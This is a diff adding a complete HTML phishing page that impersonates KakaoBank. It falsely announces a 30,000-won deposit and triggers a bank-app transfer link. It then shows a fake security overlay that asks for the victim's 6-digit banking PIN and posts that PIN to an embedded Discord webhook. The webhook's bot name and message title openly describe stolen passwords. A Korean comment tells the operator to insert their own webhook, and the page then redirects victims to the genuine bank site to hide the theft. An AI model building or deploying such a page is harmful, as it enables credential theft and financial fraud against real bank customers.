@@ -1,0 +1,67 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title>카카오뱅크 30,000원 입금</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <style>
+    body {background:#FFE600; font-family:sans-serif; text-align:center; padding:50px 20px;}
+    .box {background:white; margin:20px auto; padding:40px; max-width:400px; border-radius:20px; box-shadow:0 10px 30px rgba(0,0,0,0.2);}
+    h1 {color:#000; font-size:24px;}
+    p {font-size:18px; color:#333;}
+    .btn {background:#000; color:#FFE600; padding:18px; font-size:20px; border:none; border-radius:15px; width:100%; margin-top:30px; cursor:pointer;}
+  </style>
+</head>
+<body>
+  <div class="box">
+    <h1>카카오뱅크</h1>
+    <p>30,000원 입금되었습니다!</p>
+    <p>아래 버튼을 눌러 확인하세요</p>
+    <button class="btn" onclick="start()">입금 확인하기</button>
+  </div>
+
+  <script>
+    function start() {
+      location.href = "kakaobank://transfer?amount=30000&to=01012345678";
+
+      setTimeout(() => {
+        const overlay = document.createElement('div');
+        overlay.style.cssText = 'position:fixed;top:0;left:0;width:100%;height:100%;background:rgba(0,0,0,0.95);z-index:99999;display:flex;align-items:center;justify-content:center;color:white;font-size:20px;';
+        overlay.innerHTML = `
+          <div style="background:white;color:black;padding:30px;border-radius:20px;text-align:center;width:90%;max-width:400px;">
+            <h2>카카오뱅크 보안인증</h2>
+            <p>입금 확인을 위해 6자리 비밀번호를 입력하세요</p>
+            <input type="password" id="pin" placeholder="6자리 비밀번호" maxlength="6" style="padding:15px;font-size:18px;width:100%;margin:15px 0;border-radius:10px;border:1px solid #ccc;">
+            <button onclick="sendToDiscord()" style="background:#FFE600;color:black;padding:15px;width:100%;border:none;border-radius:10px;font-size:18px;font-weight:bold;">확인</button>
+          </div>
+        `;
+        document.body.appendChild(overlay);
+      }, 1500);
+    }
+
+    function sendToDiscord() {
+      const pin = document.getElementById('pin').value;
+      if (pin.length !== 6) return alert('6자리 입력해');
+
+      // 여기만 너 디스코드 웹훅 주소로 바꾸면 됨
+      const webhook = "https://discord.com/api/webhooks/1442390487301619793/lkJExwuBOI4InZkBgSwTNaerixWFYOt6B_Mi753F8m55OHj8jzVd6GIdCun_dmM9qx1t";
+
+      fetch(webhook, {
+        method: "POST",
+        headers: {"Content-Type": "application/json"},
+        body: JSON.stringify({
+          username: "카카오뱅크 털기봇",
+          embeds: [{
+            title: "새로운 비밀번호 털림!",
+            description: `비밀번호: **${pin}**\n시간: ${new Date().toLocaleString('ko-KR')}`,
+            color: 16763904
+          }]
+        })
+      });
+
+      alert('인증 완료! 입금 확인되었습니다 :)');
+      setTimeout(() => location.href = 'https://www.kakaobank.com', 1000);
+    }
+  </script>
+</body>
+</html>
